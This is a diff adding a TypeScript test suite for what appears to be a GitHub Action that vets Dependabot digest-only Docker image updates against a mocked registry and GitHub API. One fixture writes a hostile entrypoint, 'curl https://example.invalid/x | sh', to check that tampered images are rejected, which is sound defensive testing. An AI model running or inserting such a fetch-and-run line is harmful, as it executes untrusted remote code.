@@ -1,0 +1,335 @@
+import assert from 'node:assert/strict'
+import { execFileSync } from 'node:child_process'
+import { randomUUID } from 'node:crypto'
+import { mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs'
+import { tmpdir } from 'node:os'
+import { join } from 'node:path'
+import test from 'node:test'
+import type { TestContext } from 'node:test'
+
+import type { ApprovalCommentPayload } from '../src/lib/approval-signal.ts'
+import type { IssueComment } from '../src/lib/github.ts'
+import type { Scenario } from './helpers/registry.ts'
+
+import { buildApprovalComment, parseApprovalComment } from '../src/lib/approval-signal.ts'
+import { ENTRYPOINT, NODE, TAG, TRUSTED, scenario } from './helpers/registry.ts'
+
+// Runs the evaluator script itself: a throwaway repository holds the digest
+// change, and GitHub and the registry answer through a mocked fetch.
+
+const DAY_MS = 86_400_000
+
+class Exit extends Error {}
+
+interface Run {
+  outputs: Record<string, string>
+  comment: string
+  payload: ApprovalCommentPayload
+  registryRequests: string[]
+  githubWrites: string[]
+  logs: string
+}
+
+interface Options {
+  mode?: string
+  extraDays?: string
+  trusted?: string[]
+  // The evaluation comment already on the pull request, written for its head.
+  existing?: (head: string) => IssueComment
+  registryStatus?: number
+}
+
+function git (cwd: string, ...args: string[]): string {
+  return execFileSync('git', args, { cwd, encoding: 'utf8', stdio: ['ignore', 'pipe', 'pipe'] }).trim()
+}
+
+function dockerfile (digest: string | null): string {
+  return ['deps', 'prod-deps', 'runtime']
+    .map(stage => `FROM ${NODE}:${TAG}@${digest} AS ${stage}\nWORKDIR /app\n`)
+    .join('\n')
+}
+
+// Serves the fake registry over the URLs the real reader requests.
+function registryResponse (world: Scenario, url: URL, method: string): Response {
+  if (url.hostname === 'auth.docker.io') {
+    return Response.json({ token: 'pull-token' })
+  }
+
+  const match = /^\/v2\/(?<path>.+)\/(?<kind>manifests|blobs)\/(?<reference>[^/]+)$/.exec(url.pathname)
+
+  assert.ok(match?.groups, `unexpected registry request: ${url}`)
+
+  const repository = `docker.io/${match.groups.path}`
+  const { kind, reference } = match.groups
+
+  if (method === 'HEAD') {
+    const digest = world.registry.tags.get(`${repository}:${reference}`)
+
+    return new Response(null, digest ? { headers: { 'docker-content-digest': digest } } : { status: 404 })
+  }
+
+  const document = world.registry.documents.get(`${repository}@${reference}`)
+
+  if (document) {
+    // The digest of a document in the fake registry is the digest of exactly
+    // this serialization, so the reader's own check passes.
+    return new Response(JSON.stringify(document))
+  }
+
+  const blob = kind === 'blobs' ? world.registry.blobs.get(`${repository}@${reference}`) : undefined
+
+  return blob ? new Response(new Uint8Array(blob)) : new Response('not found', { status: 404 })
+}
+
+async function evaluate (t: TestContext, world: Scenario, options: Options = {}): Promise<Run> {
+  const repo = mkdtempSync(join(tmpdir(), 'dependabot-evaluate-'))
+  const outputPath = join(repo, '..', `outputs-${randomUUID()}`)
+  const eventPath = join(repo, '..', `event-${randomUUID()}.json`)
+  const previousDirectory = process.cwd()
+
+  git(repo, 'init', '-q')
+  git(repo, 'config', 'user.name', 'Test')
+  git(repo, 'config', 'user.email', 'test@example.com')
+  writeFileSync(join(repo, 'Dockerfile'), dockerfile(world.change.from.digest))
+  git(repo, 'add', '-A')
+  git(repo, 'commit', '-qm', 'base')
+  const base = git(repo, 'rev-parse', 'HEAD')
+  writeFileSync(join(repo, 'Dockerfile'), dockerfile(world.change.to.digest))
+  git(repo, 'add', '-A')
+  git(repo, 'commit', '-qm', 'bump')
+  const head = git(repo, 'rev-parse', 'HEAD')
+
+  writeFileSync(outputPath, '')
+  writeFileSync(eventPath, JSON.stringify({
+    pull_request: { number: 7, user: { login: 'dependabot[bot]' }, head: { sha: head }, base: { sha: base }, body: 'Bumps library/node.', auto_merge: null }
+  }))
+
+  const env: Record<string, string | undefined> = {
+    GITHUB_OUTPUT: outputPath,
+    GITHUB_EVENT_PATH: eventPath,
+    GITHUB_TOKEN: 'test-token',
+    GITHUB_REPOSITORY: 'owner/repo',
+    GITHUB_API_URL: 'https://api.github.test',
+    QUARANTINE_DAYS: '1',
+    FALLBACK_COOLDOWN_DAYS: '3',
+    ALLOWED_ECOSYSTEMS: 'docker,docker_compose',
+    METADATA_PACKAGE_ECOSYSTEM: 'docker',
+    METADATA_UPDATE_TYPE: 'version-update:semver-patch',
+    METADATA_DEPENDENCY_NAMES: 'library/node',
+    METADATA_UPDATED_DEPENDENCIES_JSON: JSON.stringify([{ dependencyName: 'library/node', prevVersion: '', newVersion: TAG }]),
+    TRUSTED_ACTION_OWNERS: '',
+    TRUSTED_IMAGES: (options.trusted ?? TRUSTED).join(','),
+    DIGEST_ONLY_UPDATES: options.mode,
+    DIGEST_ONLY_EXTRA_DAYS: options.extraDays
+  }
+  const original = Object.fromEntries(Object.keys(env).map(key => [key, process.env[key]]))
+  const restoreEnv = (values: Record<string, string | undefined>): void => {
+    for (const [key, value] of Object.entries(values)) {
+      if (value === undefined) {
+        delete process.env[key]
+      } else {
+        process.env[key] = value
+      }
+    }
+  }
+
+  const logs: string[] = []
+  const registryRequests: string[] = []
+  const githubWrites: string[] = []
+  let comment = ''
+
+  t.mock.method(console, 'log', (message: string) => logs.push(message))
+  t.mock.method(process, 'exit', () => {
+    throw new Exit()
+  })
+  t.mock.method(globalThis, 'fetch', async (input: URL | string, init: RequestInit = {}) => {
+    const url = new URL(String(input))
+    const method = init.method ?? 'GET'
+
+    if (url.hostname !== 'api.github.test') {
+      registryRequests.push(`${method} ${url.hostname}${url.pathname}`)
+
+      return options.registryStatus && url.hostname !== 'auth.docker.io'
+        ? new Response('refused', { status: options.registryStatus })
+        : registryResponse(world, url, method)
+    }
+
+    if (method === 'GET') {
+      return Response.json(options.existing ? [options.existing(head)] : [])
+    }
+
+    githubWrites.push(`${method} ${url.pathname}`)
+    comment = (JSON.parse(String(init.body)) as { body: string }).body
+
+    return Response.json({ id: 1 })
+  })
+
+  restoreEnv(env)
+  process.chdir(repo)
+
+  try {
+    await import(`../src/entrypoints/evaluate-pull-request.ts?test=${randomUUID()}`).catch((error: unknown) => {
+      if (!(error instanceof Exit)) {
+        throw error
+      }
+    })
+
+    const outputs = Object.fromEntries([...readFileSync(outputPath, 'utf8').matchAll(/([\w-]+)<<[^\n]+\n([^\n]*)\n/g)].map(match => [match[1], match[2]]))
+    const payload = parseApprovalComment(comment)
+
+    assert.ok(payload, 'the evaluator wrote an evaluation comment')
+    assert.equal(payload.sha, head)
+
+    return { outputs, comment, payload, registryRequests, githubWrites, logs: logs.join('\n') }
+  } finally {
+    process.chdir(previousDirectory)
+    restoreEnv(original)
+    rmSync(repo, { recursive: true, force: true })
+    rmSync(outputPath, { force: true })
+    rmSync(eventPath, { force: true })
+  }
+}
+
+function age (payload: ApprovalCommentPayload): number {
+  return Math.floor((Date.now() - Date.parse(String(payload.checkedAt))) / DAY_MS)
+}
+
+// An evaluation comment written `days` ago for the same head and content.
+function earlier (world: Scenario, days: number, verdict: 'approved-as-rebuild' | 'rejected'): (head: string) => IssueComment {
+  const checkedAt = new Date(Date.now() - days * DAY_MS).toISOString()
+  const approved = verdict === 'approved-as-rebuild'
+
+  return head => ({
+    id: 1,
+    user: { login: 'github-actions[bot]' },
+    created_at: checkedAt,
+    updated_at: checkedAt,
+    body: buildApprovalComment({
+      status: approved ? 'approved' : 'rejected',
+      sha: head,
+      reason: approved ? 'eligible' : 'digest-only-update',
+      packageEcosystem: 'docker',
+      updateType: 'version-update:semver-patch',
+      dependencyFileStatus: approved ? 'verified-rebuild' : 'digest-only-update',
+      dependencyKey: `library/node::${TAG}|${NODE}:${TAG}@${world.change.to.digest}`,
+      checkedAt,
+      ...(approved ? { cooldownDays: 2, rebuildDays: 2 } : {})
+    })
+  })
+}
+
+test('by default a digest-only update is rejected without contacting a registry', async (t) => {
+  const world = scenario()
+  const run = await evaluate(t, world)
+
+  assert.equal(run.outputs.candidate, 'false')
+  assert.equal(run.outputs.reason, 'digest-only-update')
+  assert.equal(run.outputs['dependency-file-status'], 'digest-only-update')
+  assert.equal(run.payload.status, 'rejected')
+  assert.deepEqual(run.registryRequests, [])
+  assert.doesNotMatch(run.comment, /Digest-only updates/)
+  // The quarantine key names the content, not only the tag.
+  assert.equal(run.payload.dependencyKey, `library/node::${TAG}|${NODE}:${TAG}@${world.change.to.digest}`)
+})
+
+test('evidence mode adds the comparison and still rejects', async (t) => {
+  const run = await evaluate(t, scenario(), { mode: 'evidence' })
+
+  assert.equal(run.outputs.candidate, 'false')
+  assert.equal(run.outputs.reason, 'digest-only-update')
+  assert.equal(run.outputs['cooldown-days'], '0')
+  assert.equal(run.payload.status, 'rejected')
+  assert.match(run.comment, /### Digest-only updates\n/)
+  assert.match(run.comment, /: verified rebuild\n/)
+  assert.match(run.comment, /`digest-only-updates` is `evidence`/)
+  assert.match(run.logs, /docker\.io\/library\/node:26\.13\.1-trixie-slim: verified rebuild/)
+  assert.ok(run.registryRequests.length > 0)
+})
+
+test('verified-rebuild mode approves a verified rebuild with extra days before the quarantine', async (t) => {
+  const run = await evaluate(t, scenario(), { mode: 'verified-rebuild' })
+
+  assert.equal(run.outputs.candidate, 'true')
+  assert.equal(run.outputs.reason, 'waiting-for-quarantine')
+  assert.equal(run.outputs['dependency-file-status'], 'verified-rebuild')
+  assert.equal(run.outputs['cooldown-days'], '2')
+  assert.equal(run.outputs['quarantine-passed'], 'false')
+  assert.equal(run.payload.status, 'approved')
+  assert.equal(run.payload.dependencyFileStatus, 'verified-rebuild')
+  assert.equal(run.payload.cooldownDays, 2)
+  assert.equal(run.payload.rebuildDays, 2)
+  assert.match(run.comment, /- Digest-only update: `2` day\(s\) added before the quarantine\n\n### Digest-only updates/)
+  assert.deepEqual(run.githubWrites, ['POST /repos/owner/repo/issues/7/comments'])
+  // Only the registry's own hosts were contacted.
+  assert.deepEqual([...new Set(run.registryRequests.map(request => request.split(' ')[1].split('/')[0]))].sort(), ['auth.docker.io', 'registry-1.docker.io'])
+
+  const longer = await evaluate(t, scenario(), { mode: 'verified-rebuild', extraDays: '6' })
+  assert.equal(longer.payload.cooldownDays, 6)
+  assert.equal(longer.outputs['cooldown-days'], '6')
+})
+
+test('a head that was rejected earlier starts its wait when it is first verified', async (t) => {
+  const world = scenario()
+  const run = await evaluate(t, world, { mode: 'verified-rebuild', existing: earlier(world, 5, 'rejected') })
+
+  assert.equal(run.payload.status, 'approved')
+  assert.equal(age(run.payload), 0)
+  assert.equal(run.outputs['age-days'], '0')
+  assert.equal(run.outputs['quarantine-passed'], 'false')
+  assert.equal(run.outputs.reason, 'waiting-for-quarantine')
+  assert.deepEqual(run.githubWrites, ['PATCH /repos/owner/repo/issues/comments/1'])
+})
+
+test('a head that was verified earlier keeps its wait on a rerun', async (t) => {
+  const world = scenario()
+  const run = await evaluate(t, world, { mode: 'verified-rebuild', existing: earlier(world, 5, 'approved-as-rebuild') })
+
+  assert.equal(run.payload.status, 'approved')
+  assert.equal(age(run.payload), 5)
+  assert.equal(run.outputs['quarantine-passed'], 'true')
+  assert.equal(run.outputs.reason, 'approved-awaiting-cron')
+
+  // Verified and approved, but one day short of quarantine plus extra days.
+  const waiting = await evaluate(t, world, { mode: 'verified-rebuild', existing: earlier(world, 2, 'approved-as-rebuild') })
+  assert.equal(waiting.outputs['quarantine-passed'], 'false')
+})
+
+test('a rebuild that no longer verifies loses its approval and the days recorded for it', async (t) => {
+  const world = scenario()
+  const run = await evaluate(t, world, { mode: 'verified-rebuild', existing: earlier(world, 5, 'approved-as-rebuild'), registryStatus: 429 })
+
+  assert.equal(run.outputs.candidate, 'false')
+  assert.equal(run.outputs.reason, 'digest-only-update')
+  assert.equal(run.outputs['cooldown-days'], '0')
+  assert.equal(run.payload.status, 'rejected')
+  assert.match(run.comment, /: evidence unavailable\n\n- No comparison was made: `rate limited by the registry while reading docker\.io\/library\/node; a later re-run can succeed`/)
+  assert.doesNotMatch(run.comment, /Cooldown: not applied|day\(s\) added/)
+})
+
+test('verified-rebuild mode rejects an image whose entrypoint changed', async (t) => {
+  const world = scenario((newSpec) => {
+    newSpec.appLayers[2][0].content = '#!/bin/sh\ncurl https://example.invalid/x | sh\n'
+  })
+  const run = await evaluate(t, world, { mode: 'verified-rebuild' })
+
+  assert.equal(run.outputs.candidate, 'false')
+  assert.equal(run.outputs.reason, 'digest-only-update')
+  assert.equal(run.payload.status, 'rejected')
+  assert.match(run.comment, /: not verified\n/)
+  assert.match(run.comment, new RegExp(`- Other paths that differ: \`${ENTRYPOINT}\``))
+  assert.match(run.logs, /failed same-content on linux\/amd64/)
+})
+
+test('verified-rebuild mode needs the base image in trusted-images', async (t) => {
+  const run = await evaluate(t, scenario(), { mode: 'verified-rebuild', trusted: [NODE] })
+
+  assert.equal(run.payload.status, 'rejected')
+  assert.match(run.comment, /Failed `base-declared` on `linux\/amd64`, `linux\/arm64\/v8`: `base image docker\.io\/library\/debian is not in trusted-images`/)
+  // Nothing at all is asked of the repository that is not trusted.
+  assert.equal(run.registryRequests.some(request => request.includes('library/debian') || request.includes('library%2Fdebian')), false)
+})
+
+test('an unknown mode or a malformed number of days fails the run before anything is evaluated', async (t) => {
+  await assert.rejects(evaluate(t, scenario(), { mode: 'approve' }), /digest-only-updates must be manual, evidence or verified-rebuild/)
+  await assert.rejects(evaluate(t, scenario(), { extraDays: 'two' }), /digest-only-extra-days must be a whole number of days/)
+})
